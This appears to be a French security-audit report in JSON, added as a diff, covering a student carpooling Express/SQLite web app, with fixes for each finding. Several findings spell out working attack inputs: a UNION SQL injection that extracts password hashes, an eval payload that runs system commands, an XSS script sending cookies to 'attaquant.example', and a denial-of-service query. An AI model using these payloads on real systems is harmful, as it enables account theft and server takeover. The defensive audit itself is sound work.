@@ -1,0 +1,349 @@
+[
+  {
+    "axe": "securite",
+    "titre": "Injection SQL par le paramètre « ville » de la recherche de trajets (GET /)",
+    "severite": "critique",
+    "fichier": "routes/trajets.js",
+    "lignes": "16-18",
+    "occurrences": [
+      {
+        "fichier": "routes/trajets.js",
+        "ligne": 19
+      }
+    ],
+    "preuve": "  const ville = req.query.ville || \"\";\n  const sql = \"SELECT t.*, m.prenom, m.telephone, m.email, m.avatar FROM trajets t JOIN membres m ON m.id = t.conducteur_id \" +\n    \"WHERE t.depart LIKE '%\" + ville + \"%' ORDER BY t.date\";",
+    "langage": "js",
+    "probleme": "req.query.ville est concaténé tel quel dans la requête SQL, sans authentification ni validation. Un visiteur anonyme envoie GET /?ville=' UNION SELECT id,1,email,mot_de_passe,'2024-01-01',1,1,prenom,jeton_reinit,email,avatar FROM membres-- (11 colonnes, comme t.* + 4) : la page d'accueil affiche alors, à la place des trajets, l'e-mail et l'empreinte SHA-1 du mot de passe de chaque membre (titre « depart → arrivee ») et son jeton de réinitialisation (à la place du téléphone). Il peut aussi lire toute la base et, combiné au paramètre « filtre », injecter une ligne pour garantir l'exécution de l'eval (voir constat suivant).",
+    "correction": "Requête paramétrée et liste de colonnes minimale :\nconst ville = String(req.query.ville || \"\").slice(0, 80);\nconst sql = \"SELECT t.*, m.prenom, m.avatar FROM trajets t JOIN membres m ON m.id = t.conducteur_id WHERE t.depart LIKE ? ORDER BY t.date\";\ndb.all(sql, [\"%\" + ville + \"%\"], function (err, lignes) { ... });",
+    "reference": "OWASP A03:2021 – Injection",
+    "origine": "agent"
+  },
+  {
+    "axe": "securite",
+    "titre": "Exécution de code arbitraire côté serveur via eval(req.query.filtre) (GET /)",
+    "severite": "critique",
+    "fichier": "routes/trajets.js",
+    "lignes": "22-24",
+    "occurrences": [
+      {
+        "fichier": "views/index.ejs",
+        "ligne": 12
+      },
+      {
+        "fichier": "views/index.ejs",
+        "ligne": 13
+      }
+    ],
+    "preuve": "    if (req.query.filtre) {\n      liste = lignes.filter(function (trajet) { return eval(req.query.filtre); });\n    }",
+    "langage": "js",
+    "probleme": "Le paramètre de requête « filtre » est évalué comme du JavaScript pour chaque trajet, sans compte. Le formulaire (views/index.ejs) envoie même du code (« trajet.prix <= 3 ») comme valeur. Un attaquant envoie GET /?filtre=require('child_process').execSync('id > public/x.txt') (require est dans la portée du module) puis lit /public/x.txt : exécution de commandes système avec les droits du processus Node, lecture de process.env (clé d'API, secret de session), prise de contrôle du serveur. Si la table est vide, l'injection SQL du paramètre « ville » permet de fabriquer une ligne pour déclencher l'eval. Le scanner proposait « majeure » : relevé à « critique » (RCE à distance sans compte).",
+    "correction": "Supprimer eval et utiliser une liste blanche de filtres nommés :\nconst FILTRES = { \"prix-max-3\": t => t.prix <= 3, \"places-min-2\": t => t.places >= 2 };\nconst f = FILTRES[req.query.filtre];\nif (f) liste = lignes.filter(f);\net dans views/index.ejs : <option value=\"prix-max-3\">, <option value=\"places-min-2\">.",
+    "reference": "OWASP A03:2021 – Injection",
+    "origine": "scanner"
+  },
+  {
+    "axe": "securite",
+    "titre": "Racine du dépôt servie en statique : base SQLite covoit.db et code source téléchargeables",
+    "severite": "critique",
+    "fichier": "server.js",
+    "lignes": "12",
+    "occurrences": [
+      {
+        "fichier": "db.js",
+        "ligne": 3
+      }
+    ],
+    "preuve": "app.use(express.static(__dirname));",
+    "langage": "js",
+    "probleme": "express.static(__dirname) publie tout le dossier du projet. La base est créée à ./covoit.db (db.js ligne 3), donc à la racine servie quand l'application est lancée par npm start. Un visiteur anonyme télécharge GET /covoit.db et obtient toute la table membres (e-mails, téléphones, empreintes SHA-1 des mots de passe, jetons de réinitialisation), ainsi que /routes/compte.js, /package.json, etc. Le fichier .env et le dossier .git ne sont pas servis (fichiers commençant par un point ignorés par défaut par serve-static), mais leur contenu reste exposé par le dépôt lui-même (voir constat sur les secrets).",
+    "correction": "Ne servir que le dossier public, et placer la base hors de la racine web :\nconst path = require(\"path\");\napp.use(\"/public\", express.static(path.join(__dirname, \"public\"), { index: false }));\n// db.js : new sqlite3.Database(process.env.DB_PATH || path.join(__dirname, \"data\", \"covoit.db\"))\n(les vues référencent déjà /public/..., les chemins restent valides).",
+    "reference": "OWASP A05:2021 – Mauvaise configuration de sécurité",
+    "origine": "agent"
+  },
+  {
+    "axe": "securite",
+    "titre": "Secrets réels commités dans .env (clé d'API « live » de géocodage, secret de session) et secret de session codé en dur dans server.js",
+    "severite": "critique",
+    "fichier": ".env",
+    "lignes": "2-3",
+    "occurrences": [
+      {
+        "fichier": "server.js",
+        "ligne": 14
+      },
+      {
+        "fichier": ".gitignore",
+        "ligne": 1
+      }
+    ],
+    "preuve": "SESSION_SECRET=covo****\nGEOCODAGE_CLE=gk_l****",
+    "langage": "ini",
+    "probleme": "Le fichier .env est suivi par git (commit « Version initiale ») et .gitignore n'exclut que node_modules/. Quiconque a accès au dépôt ou à son historique récupère la clé GEOCODAGE_CLE (préfixe indiquant une clé « live », donc de production) et l'utilise à vos frais ou épuise le quota. Le secret de session est en plus faible et devinable (nom du projet + année) et identique à la valeur par défaut codée en dur dans server.js ligne 14 : il permet de signer des identifiants de session arbitraires (fixation de session) et reste actif même si .env est retiré.",
+    "correction": "1) Révoquer la clé de géocodage et changer le secret de session ; 2) purger .env de l'historique (git filter-repo --path .env --invert-paths) ; 3) ajouter .env à .gitignore et committer un .env.example aux valeurs factices ; 4) supprimer la valeur par défaut et refuser de démarrer sans secret :\nif (!process.env.SESSION_SECRET) throw new Error(\"SESSION_SECRET manquant\");\nsecret: process.env.SESSION_SECRET, // 32 octets aléatoires : crypto.randomBytes(32).toString(\"hex\")",
+    "reference": "OWASP A07:2021 – Défaillances d'identification et d'authentification",
+    "origine": "scanner"
+  },
+  {
+    "axe": "securite",
+    "titre": "XSS stockée dans les commentaires de trajet (<%- c.texte %>), publiables sans compte",
+    "severite": "critique",
+    "fichier": "views/trajet.ejs",
+    "lignes": "19-22",
+    "occurrences": [
+      {
+        "fichier": "routes/trajets.js",
+        "ligne": 44
+      }
+    ],
+    "preuve": "  <% commentaires.forEach(function (c) { %>\n    <div class=\"commentaire\">\n      <strong><%= c.auteur %></strong>\n      <p><%- c.texte %></p>",
+    "langage": "ejs",
+    "probleme": "POST /trajet/:id/commentaire enregistre req.body.texte sans authentification ni filtrage, puis la vue l'affiche sans échappement. Un anonyme publie texte=<script>fetch('https://attaquant.example/?c='+document.cookie)</script> : chaque visiteur de la page du trajet exécute le script, et comme le cookie de session n'est pas HttpOnly (server.js ligne 17), l'attaquant récupère connect.sid et usurpe la session des membres connectés. Le champ auteur, lui, est bien échappé (<%= %>) mais librement choisi (usurpation de nom). Sévérité relevée à « critique » par la relecture : injection exploitable immédiatement, sans compte, contre tous les visiteurs de la page.",
+    "correction": "Échapper la sortie : <p><%= c.texte %></p>. Si une mise en forme est voulue, assainir à l'enregistrement (sanitize-html avec une liste blanche de balises). Exiger une session pour commenter et prendre l'auteur depuis req.session.membre. Ajouter une Content-Security-Policy (voir constat sur les en-têtes).",
+    "reference": "OWASP A03:2021 – Injection",
+    "origine": "scanner"
+  },
+  {
+    "axe": "securite",
+    "titre": "IDOR : POST /compte/:id/profil modifie le profil de n'importe quel membre",
+    "severite": "majeure",
+    "fichier": "routes/compte.js",
+    "lignes": "27-30",
+    "occurrences": [],
+    "preuve": "router.post(\"/:id/profil\", function (req, res, next) {\n  if (!req.session.membre) return res.redirect(\"/\");\n  db.run(\"UPDATE membres SET prenom = ?, telephone = ? WHERE id = ?\",\n    [req.body.prenom, req.body.telephone, req.params.id], function (err) {",
+    "langage": "js",
+    "probleme": "La route vérifie seulement qu'une session existe, puis met à jour le membre dont l'id est dans l'URL. Un membre connecté (id 5) envoie POST /compte/1/profil avec telephone=06XXXXXXXX : le téléphone du conducteur 1, affiché publiquement sur la liste des trajets, devient celui de l'attaquant, qui reçoit les appels des passagers (fraude, harcèlement). En itérant les id, il réécrit tous les profils.",
+    "correction": "Ignorer l'id d'URL et utiliser celui de la session :\nrouter.post(\"/profil\", exigerConnexion, function (req, res, next) {\n  db.run(\"UPDATE membres SET prenom = ?, telephone = ? WHERE id = ?\",\n    [req.body.prenom, req.body.telephone, req.session.membre.id], ...);\n});\n(ou renvoyer 403 si Number(req.params.id) !== req.session.membre.id).",
+    "reference": "OWASP A01:2021 – Contrôle d'accès défaillant",
+    "origine": "agent"
+  },
+  {
+    "axe": "securite",
+    "titre": "Mots de passe hachés en SHA-1 sans sel ni facteur de coût",
+    "severite": "majeure",
+    "fichier": "routes/compte.js",
+    "lignes": "7-9",
+    "occurrences": [
+      {
+        "fichier": "routes/compte.js",
+        "ligne": 12
+      }
+    ],
+    "preuve": "function hacher(mdp) {\n  return crypto.createHash(\"sha1\").update(mdp).digest(\"hex\");\n}",
+    "langage": "js",
+    "probleme": "Les empreintes sont du SHA-1 brut : deux mots de passe identiques donnent la même empreinte et un GPU teste des milliards de candidats par seconde (ou une table arc-en-ciel suffit). Or ces empreintes sont récupérables sans compte via /covoit.db ou l'injection SQL : l'attaquant retrouve la plupart des mots de passe en clair, réutilisables sur l'ENT universitaire puisque le login est l'e-mail universitaire.",
+    "correction": "Utiliser argon2id ou bcrypt et vérifier après lecture par e-mail :\nconst argon2 = require(\"argon2\");\n// inscription : const hash = await argon2.hash(mdp);\ndb.get(\"SELECT * FROM membres WHERE email = ?\", [email], async (err, membre) => {\n  const ok = membre && await argon2.verify(membre.mot_de_passe, String(req.body.mdp));\n});\nPrévoir une migration (rehachage à la prochaine connexion réussie).",
+    "reference": "OWASP A02:2021 – Défaillances cryptographiques",
+    "origine": "scanner"
+  },
+  {
+    "axe": "securite",
+    "titre": "Cookie de session sans HttpOnly, Secure ni SameSite, et formulaires POST sans jeton CSRF",
+    "severite": "majeure",
+    "fichier": "server.js",
+    "lignes": "13-18",
+    "occurrences": [
+      {
+        "fichier": "routes/compte.js",
+        "ligne": 27
+      },
+      {
+        "fichier": "routes/trajets.js",
+        "ligne": 44
+      }
+    ],
+    "preuve": "app.use(session({\n  secret: process.env.SESSION_SECRET || \"covo****\",\n  resave: true,\n  saveUninitialized: true,\n  cookie: { secure: false, httpOnly: false },\n}));",
+    "langage": "js",
+    "probleme": "httpOnly: false rend connect.sid lisible par JavaScript : la XSS des commentaires suffit à voler la session. secure: false et un serveur en HTTP simple (app.listen sans TLS) font circuler le cookie en clair sur le Wi-Fi du campus. SameSite n'est pas défini et aucun jeton CSRF n'existe : un site tiers peut soumettre un formulaire vers /compte/:id/profil au nom d'un membre connecté dans les navigateurs qui n'appliquent pas Lax par défaut. saveUninitialized: true crée en plus une session (MemoryStore, non prévu pour la production) pour chaque visiteur.",
+    "correction": "app.set(\"trust proxy\", 1); // derrière un proxy TLS\napp.use(session({\n  secret: process.env.SESSION_SECRET, name: \"sid\", resave: false, saveUninitialized: false,\n  cookie: { secure: true, httpOnly: true, sameSite: \"lax\", maxAge: 2 * 60 * 60 * 1000 },\n  store: /* connect-sqlite3 ou équivalent */\n}));\net ajouter un jeton CSRF (csrf-sync ou csrf-csrf) sur les routes POST.",
+    "reference": "OWASP A05:2021 – Mauvaise configuration de sécurité",
+    "origine": "scanner"
+  },
+  {
+    "axe": "securite",
+    "titre": "Dépendances figées sur des versions vulnérables (express, ejs, sqlite3, axios, moment)",
+    "severite": "majeure",
+    "fichier": "package.json",
+    "lignes": "12-16",
+    "occurrences": [
+      {
+        "fichier": "package.json",
+        "ligne": 10
+      }
+    ],
+    "preuve": "    \"ejs\": \"3.1.6\",\n    \"express\": \"4.17.1\",\n    \"express-session\": \"1.17.0\",\n    \"moment\": \"2.29.3\",\n    \"sqlite3\": \"5.0.2\"",
+    "langage": "json",
+    "probleme": "Versions vérifiées dans les plages vulnérables. express 4.17.1 embarque qs 6.7.0 (CVE-2022-24999 : GET /?a[__proto__]b&a[__proto__]&a[length]=100000000 bloque le processus, sans compte) et body-parser 1.19.0 (CVE-2024-45590 : déni de service sur express.urlencoded({ extended: true }), utilisé en server.js ligne 11), plus CVE-2024-29041 et CVE-2024-43796 sur res.redirect. sqlite3 5.0.2 (CVE-2022-43441, < 5.1.5) : un paramètre lié de type objet peut faire planter ou détourner le binding ; ici req.body.* et req.params.id sont liés directement et extended: true permet d'envoyer des objets (auteur[x]=y). ejs 3.1.6 (CVE-2022-29078, < 3.1.7 ; CVE-2024-33883, < 3.1.10) : non exploitable en l'état car res.render ne reçoit jamais req.query, mais vulnérable dès qu'il le recevra. axios 0.27.2 : CVE-2023-45857 (fuite du jeton XSRF, côté navigateur, faible impact ici — le scanner la présente à tort comme une SSRF) et CVE-2025-27152 (< 0.30.0, SSRF avec URL absolue ; URL fixe ici). moment 2.29.3 : CVE-2022-31129 (ReDoS, corrigée en 2.29.4) ; bibliothèque en maintenance. Pas de package-lock.json : les dépendances transitives ne sont pas figées.",
+    "correction": "Mettre à jour puis committer le lockfile : express ≥ 4.21.2 (ou 5.x), ejs ≥ 3.1.10, sqlite3 ≥ 5.1.7, axios dernière 1.x, moment ≥ 2.29.4 (ou migration vers date-fns / Intl.DateTimeFormat). Exécuter npm audit en CI. Passer express.urlencoded({ extended: false }) et valider le type des champs (voir constat A04).",
+    "reference": "OWASP A06:2021 – Composants vulnérables et obsolètes",
+    "origine": "scanner"
+  },
+  {
+    "axe": "securite",
+    "titre": "Téléphones (et e-mails) des conducteurs exposés aux visiteurs anonymes sur la page d'accueil",
+    "severite": "majeure",
+    "fichier": "views/index.ejs",
+    "lignes": "28",
+    "occurrences": [
+      {
+        "fichier": "routes/trajets.js",
+        "ligne": 17
+      }
+    ],
+    "preuve": "          <p class=\"details\"><%= t.dateLisible %> · <%= t.prix %> € · <%= t.prenom %> · <%= t.telephone %></p>",
+    "langage": "ejs",
+    "probleme": "GET / est public et la requête charge m.telephone et m.email de chaque conducteur ; la vue affiche le prénom et le numéro de téléphone. N'importe qui (y compris un robot) aspire en une requête la liste prénom + téléphone de tous les conducteurs du campus, sans compte ni réservation : démarchage, harcèlement, non-conformité RGPD (minimisation).",
+    "correction": "Retirer m.telephone et m.email de la requête de liste ; n'afficher le téléphone qu'à un membre connecté ayant une réservation sur le trajet (contrôle côté serveur dans GET /trajet/:id).",
+    "reference": "OWASP A01:2021 – Contrôle d'accès défaillant",
+    "origine": "agent"
+  },
+  {
+    "axe": "securite",
+    "titre": "Session non régénérée à la connexion (fixation de session), sans expiration ni déconnexion, contenant l'empreinte du mot de passe",
+    "severite": "majeure",
+    "fichier": "routes/compte.js",
+    "lignes": "15-17",
+    "occurrences": [
+      {
+        "fichier": "server.js",
+        "ligne": 16
+      },
+      {
+        "fichier": "server.js",
+        "ligne": 21
+      }
+    ],
+    "preuve": "      if (!membre) return res.status(401).render(\"index\", { trajets: [], ville: \"\", erreur: true });\n      req.session.membre = membre;\n      res.redirect(\"/\");",
+    "langage": "js",
+    "probleme": "L'identifiant de session créé avant authentification (saveUninitialized: true) est conservé après la connexion. Un attaquant qui obtient un sid valide en visitant le site et l'implante dans le navigateur de la victime (XSS, sous-domaine, poste partagé — ou en le signant lui-même avec le secret commité) récupère la session une fois la victime connectée. Aucune expiration (maxAge absent) ni route de déconnexion. La ligne complète du membre (mot_de_passe, jeton_reinit) est stockée en session et copiée dans res.locals pour toutes les vues.",
+    "correction": "req.session.regenerate(function (err) {\n  if (err) return next(err);\n  req.session.membre = { id: membre.id, prenom: membre.prenom };\n  res.redirect(\"/\");\n});\nAjouter cookie.maxAge, une route POST /compte/deconnexion (req.session.destroy) et rolling: true si besoin.",
+    "reference": "OWASP A07:2021 – Défaillances d'identification et d'authentification",
+    "origine": "agent"
+  },
+  {
+    "axe": "securite",
+    "titre": "Jeton de réinitialisation de mot de passe prévisible (Math.random), sans expiration et stocké en clair",
+    "severite": "mineure",
+    "fichier": "routes/compte.js",
+    "lignes": "21-23",
+    "occurrences": [],
+    "preuve": "router.post(\"/mot-de-passe-oublie\", function (req, res) {\n  const jeton = Math.random().toString(36).slice(2, 10);\n  db.run(\"UPDATE membres SET jeton_reinit = ? WHERE email = ?\", [jeton, req.body.email]);",
+    "langage": "js",
+    "probleme": "Le jeton fait 8 caractères base36 issus de Math.random (générateur non cryptographique, prédictible), n'expire jamais et est stocké en clair, donc lisible via /covoit.db ou l'injection SQL. N'importe qui peut aussi régénérer le jeton de n'importe quel e-mail sans limite. Aucune route ne consomme encore ce jeton (et aucun e-mail n'est envoyé) : impact actuel limité, mais la faille devient critique (prise de compte) dès que la réinitialisation sera branchée.",
+    "correction": "const jeton = crypto.randomBytes(32).toString(\"base64url\");\nconst empreinte = crypto.createHash(\"sha256\").update(jeton).digest(\"hex\");\n// stocker empreinte + expiration (15-30 min), usage unique, envoyer le jeton uniquement par e-mail, limiter le débit.",
+    "reference": "OWASP A02:2021 – Défaillances cryptographiques",
+    "origine": "agent"
+  },
+  {
+    "axe": "securite",
+    "titre": "Aucune limitation de débit ni validation de schéma sur la connexion, le mot de passe oublié et les commentaires",
+    "severite": "mineure",
+    "fichier": "routes/compte.js",
+    "lignes": "11-12",
+    "occurrences": [
+      {
+        "fichier": "routes/compte.js",
+        "ligne": 21
+      },
+      {
+        "fichier": "routes/trajets.js",
+        "ligne": 44
+      },
+      {
+        "fichier": "server.js",
+        "ligne": 11
+      }
+    ],
+    "preuve": "router.post(\"/connexion\", function (req, res, next) {\n  db.get(\"SELECT * FROM membres WHERE email = ? AND mot_de_passe = ?\", [req.body.email, hacher(req.body.mdp)],",
+    "langage": "js",
+    "probleme": "Un attaquant enchaîne sans frein des milliers d'essais de mots de passe sur /compte/connexion, réécrit en boucle les jetons de /compte/mot-de-passe-oublie et inonde /trajet/:id/commentaire (champs sans limite de taille, trajet_id non vérifié, auteur libre). Avec express.urlencoded({ extended: true }), les champs peuvent arriver sous forme d'objets ou de tableaux (mdp[]=a fait lever une exception dans hacher, d'où une erreur 500 avec la pile d'appels ; auteur[x]=y atteint le binding sqlite3).",
+    "correction": "express-rate-limit sur /compte/connexion (ex. 5 essais / 15 min par IP et par e-mail) et /compte/mot-de-passe-oublie ; validation de schéma (zod ou express-validator) : chaînes, longueurs max (texte ≤ 1000, auteur ≤ 50), e-mail valide, id entier existant ; express.urlencoded({ extended: false, limit: \"10kb\" }).",
+    "reference": "OWASP A04:2021 – Conception non sécurisée",
+    "origine": "agent"
+  },
+  {
+    "axe": "securite",
+    "titre": "Erreurs du géocodage non gérées sur la route publique GET / : arrêt du processus Node et épuisement du quota de la clé de production",
+    "severite": "mineure",
+    "fichier": "routes/trajets.js",
+    "lignes": "25-26",
+    "occurrences": [
+      {
+        "fichier": "routes/trajets.js",
+        "ligne": 9
+      },
+      {
+        "fichier": "routes/trajets.js",
+        "ligne": 12
+      },
+      {
+        "fichier": "routes/trajets.js",
+        "ligne": 19
+      }
+    ],
+    "preuve": "    for (const trajet of liste) {\n      trajet.position = await coordonnees(trajet.depart);",
+    "langage": "js",
+    "probleme": "Impact de disponibilité, distinct du surcoût des appels N+1 traité en Green IT. Les appels à l'API de géocodage partent du callback async de db.all, sans try/catch ni délai d'expiration : si l'API est lente, en erreur (quota dépassé, panne) ou répond sans « resultats » (data.resultats[0] lève une exception, l. 12), la promesse rejetée n'est gérée par personne et, sous Node ≥ 15, le processus s'arrête : le site entier devient indisponible. La route est publique et chaque affichage consomme la clé de production : un robot qui rafraîchit l'accueil épuise le quota, ce qui provoque justement ces erreurs.",
+    "correction": "Supprimer l'appel tant que la position n'est utilisée par aucune vue (voir constat Green IT), ou géocoder une seule fois à la création du trajet et stocker les coordonnées. Si un appel reste nécessaire : axios.get(url, { timeout: 3000 }) dans un try/catch avec repli (position = null), et passer les erreurs à next(err) :\ndb.all(sql, params, async function (err, lignes) {\n  try { … } catch (e) { return next(e); }\n});",
+    "reference": "OWASP A04:2021 – Conception non sécurisée",
+    "origine": "agent"
+  },
+  {
+    "axe": "securite",
+    "titre": "En-têtes de sécurité HTTP absents (pas de helmet ni de CSP, X-Powered-By exposé)",
+    "severite": "mineure",
+    "fichier": "server.js",
+    "lignes": "8-11",
+    "occurrences": [],
+    "preuve": "const app = express();\n\napp.set(\"view engine\", \"ejs\");\napp.use(express.urlencoded({ extended: true }));",
+    "langage": "js",
+    "probleme": "Aucun Content-Security-Policy (la XSS des commentaires s'exécute sans obstacle), pas de X-Frame-Options/frame-ancestors (clickjacking sur les formulaires), pas de HSTS ni de X-Content-Type-Options ; l'en-tête X-Powered-By: Express annonce le framework et facilite le ciblage des CVE de la version 4.17.1.",
+    "correction": "const helmet = require(\"helmet\");\napp.disable(\"x-powered-by\");\napp.use(helmet({ contentSecurityPolicy: { directives: {\n  \"script-src\": [\"'self'\", \"https://unpkg.com\"], \"style-src\": [\"'self'\", \"https://unpkg.com\", \"https://cdnjs.cloudflare.com\"],\n  \"img-src\": [\"'self'\", \"https://tile.openstreetmap.org\"], \"frame-src\": [\"https://www.openstreetmap.org\"] } } }));\n(déplacer l'attribut onclick de views/trajet.ejs ligne 14 dans carte.js).",
+    "reference": "OWASP A05:2021 – Mauvaise configuration de sécurité",
+    "origine": "scanner"
+  },
+  {
+    "axe": "securite",
+    "titre": "Traces d'erreur détaillées renvoyées au client (gestionnaire d'erreurs par défaut, NODE_ENV non défini)",
+    "severite": "mineure",
+    "fichier": "routes/trajets.js",
+    "lignes": "19-20",
+    "occurrences": [
+      {
+        "fichier": "routes/trajets.js",
+        "ligne": 36
+      },
+      {
+        "fichier": "routes/compte.js",
+        "ligne": 14
+      },
+      {
+        "fichier": "routes/compte.js",
+        "ligne": 31
+      },
+      {
+        "fichier": "package.json",
+        "ligne": 7
+      }
+    ],
+    "preuve": "  db.all(sql, async function (err, lignes) {\n    if (err) return next(err);",
+    "langage": "js",
+    "probleme": "Les erreurs passent à next(err) sans gestionnaire personnalisé, et npm start lance node server.js sans NODE_ENV=production : Express renvoie alors la pile d'appels. GET /?ville=' affiche le message SQLITE_ERROR, qui confirme l'injection SQL et guide son exploitation ; les erreurs JavaScript (ex. mdp[]=a sur /compte/connexion) renvoient la pile d'appels avec les chemins du serveur.",
+    "correction": "Ajouter en fin de server.js :\napp.use(function (err, req, res, next) {\n  console.error(err);\n  res.status(500).send(\"Une erreur est survenue.\");\n});\net lancer en production avec NODE_ENV=production.",
+    "reference": "OWASP A05:2021 – Mauvaise configuration de sécurité",
+    "origine": "agent"
+  },
+  {
+    "axe": "securite",
+    "titre": "Feuilles de style et script tiers chargés depuis des CDN sans attribut integrity (SRI)",
+    "severite": "mineure",
+    "fichier": "views/partials/entete.ejs",
+    "lignes": "7-10",
+    "occurrences": [],
+    "preuve": "  <link rel=\"stylesheet\" href=\"https://unpkg.com/leaflet@1.9.4/dist/leaflet.css\">\n  <link rel=\"stylesheet\" href=\"https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.1/css/all.css\">\n  <link rel=\"stylesheet\" href=\"/public/css/style.css\">\n  <script src=\"https://unpkg.com/leaflet@1.9.4/dist/leaflet.js\"></script>",
+    "langage": "ejs",
+    "probleme": "leaflet.js (unpkg) et les CSS Leaflet / Font Awesome (unpkg, cdnjs) sont chargés sur toutes les pages sans vérification d'intégrité : si le CDN ou le paquet est compromis, le script injecté s'exécute dans l'origine du site avec accès au cookie de session non HttpOnly.",
+    "correction": "Ajouter integrity=\"sha384-…\" et crossorigin=\"anonymous\" avec les empreintes publiées (leafletjs.com/download.html, cdnjs) ou héberger ces fichiers dans public/.",
+    "reference": "OWASP A08:2021 – Défaillances d'intégrité des logiciels et des données",
+    "origine": "agent"
+  }
+]
